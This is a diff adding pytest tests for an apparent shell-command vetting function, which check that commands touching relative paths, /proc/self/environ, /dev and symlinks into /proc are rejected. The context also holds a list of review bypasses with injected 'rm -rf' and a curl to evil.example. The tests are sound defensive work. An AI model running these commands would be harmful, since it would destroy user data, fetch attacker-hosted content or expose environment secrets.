@@ -396,6 +396,34 @@ def test_no_program_accepts_every_option():
             assert check.flags is not None, name
 
 
+@pytest.mark.parametrize(
+    "command",
+    [
+        "ls a", "ls notes.txt", "ls ./a", "ls ../a", "ls ..", "ls .", "ls -la src/", "du -sh notes", "du -sh ./notes", "df notes", "lsblk ../x",
+        "which ../x", "systemctl status ./x", "journalctl ./x", "date -d ../x", "ps -p 1 -o pid ./x",
+        "du -sh /proc/self", "du -sh /proc", "du -h /etc/../proc/self/environ", "ls /dev", "ls /dev/shm", "ls /sys/firmware/efi", "ls /proc/self/fd",
+        "df /dev/stdin", "lsblk /dev/stdin", "lsblk /dev/fd/0", "journalctl /proc/self/environ", "sensors /proc/self/environ", "ls /sys/firmware",
+        "du --max-depth=/proc 1",
+    ],
+)
+def test_vet_relative_and_kernel_paths_are_not_ready(command):
+    assert not isinstance(fb.vet(command, has), fb.Ready), command
+
+
+def test_vet_a_symlink_into_proc_is_not_ready(tmp_path):
+    (tmp_path / "env").symlink_to("/proc/self/environ")
+    assert not isinstance(fb.vet(f"du -h {tmp_path}/env", has, home=tmp_path), fb.Ready)
+    assert isinstance(fb.vet(f"du -h {tmp_path}", has, home=tmp_path), fb.Ready)
+
+
+@pytest.mark.parametrize(
+    "command",
+    ["ls", "ls -la", "du -sh", "lsblk /dev/nvme0n1", "lsblk -f /dev/sda1", "df -h /dev/nvme0n1p2", "df -h /", "ls -la /tmp", "du -sh /var/log", "systemctl status pod-daemon.service", "date +%Y/%m/%d"],
+)
+def test_vet_absolute_paths_outside_the_kernel_trees_and_plain_names_stay_ready(command):
+    assert isinstance(fb.vet(command, has), fb.Ready), command
+
+
 # 2026-10-20 的安全檢視找到、舊的黑名單放過的指令：白名單下一個都不能是 Ready
 REVIEW_BYPASSES = [
     "echo `rm -rf ~/x`", "ls `curl https://evil.example/x`", "echo $(rm -rf ~/x)",
